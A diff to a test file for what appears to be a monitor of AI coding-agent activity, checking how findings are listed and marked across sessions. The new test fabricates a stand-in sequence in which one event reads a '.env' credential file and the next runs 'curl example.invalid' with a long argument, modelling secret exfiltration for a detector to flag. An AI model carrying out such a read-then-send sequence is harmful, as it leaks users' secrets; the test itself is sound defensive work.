@@ -7,6 +7,8 @@ import { Readable } from "node:stream";
 import { serveStdio } from "../../src/cli/mcp.ts";
 import { handleLine } from "../../src/mcp/server.ts";
 import { runScan } from "../../src/scan.ts";
+import { migrate } from "../../src/store/schema.ts";
+import { open } from "../../src/store/sqlite.ts";
 
 setDefaultTimeout(60_000);
 
@@ -75,7 +77,7 @@ describe("tools", () => {
   });
 
   test("list_findings filters by level, rule and session prefix", () => {
-    expect(JSON.parse(call("list_findings", { level: "high", rule: "hit", session: "sess-" }).text)).toHaveLength(1);
+    expect(JSON.parse(call("list_findings", { level: "high", rule: "hit", session: "sess-" }).text)).toMatchObject([{ rule: "hit", result: "unknown", action: expect.stringMatching(/^hitcmd .*masked/), event_ids: [expect.any(String)] }]); // no result line in the transcript
     expect(JSON.parse(call("list_findings", { level: "low" }).text)).toHaveLength(0);
     expect(JSON.parse(call("list_findings", { session: "zzz" }).text)).toHaveLength(0);
     expect(call("list_findings", { level: "loud" }).isError).toBe(true);
@@ -86,6 +88,26 @@ describe("tools", () => {
     expect(s.events).toHaveLength(2);
     expect(s.events[1].findings).toEqual(["high: hit"]);
     expect(call("show_session", { session: "nope" }).isError).toBe(true);
+  });
+
+  test("every step of a finding is marked by time, also in another session, and the action is its last step, cut", () => {
+    const dbPath = join(base, "steps.db");
+    const w = open(dbPath);
+    migrate(w);
+    const e = (id: string, n: number, session_id: string, o: object = {}) => ({ id, ts: `2026-11-07T10:00:0${n}.000Z`, seq: n, session_id, outcome: "success", ...o });
+    const read = e("read", 1, "s-one", { agent_id: "a1", target_path: "/home/x/.env" }), send = e("send", 2, "s-two", { command_line: `curl example.invalid ${"x".repeat(500)}` });
+    for (const s of [read, send]) {
+      w.prepare("INSERT INTO sessions (session_id, agent, first_ts, last_ts, event_count) VALUES (?, 'claude_code', ?, ?, 1)").run(s.session_id, s.ts, s.ts);
+      w.prepare(`INSERT INTO events (id, source_file, schema_version, agent, session_id, ts, seq, category, raw_file, raw_line)
+        VALUES (?, 'x', '0.1', 'claude_code', ?, ?, ?, 'tool_call', 'x', 1)`).run(s.id, s.session_id, s.ts, s.seq);
+    }
+    w.prepare("INSERT INTO findings (id, rule_id, level, ts, session_id, message, events) VALUES ('f', 'r', 'high', ?, 's-one', 'm', ?)").run(read.ts, JSON.stringify([send, read]));
+    w.close();
+    const marks = (session: string) => JSON.parse(call("show_session", { session }, { ...ctx, dbPath }).text).events[0].findings;
+    expect([marks("s-one"), marks("s-two")]).toEqual([["high: r (step 1 of 2)"], ["high: r (step 2 of 2)"]]);
+    const [f] = JSON.parse(call("list_findings", {}, { ...ctx, dbPath }).text);
+    expect(f.action).toMatch(/^curl example\.invalid x+\.\.\.$/);
+    expect(f.action).toHaveLength(123);
   });
 
   test("query is read-only and capped", () => {
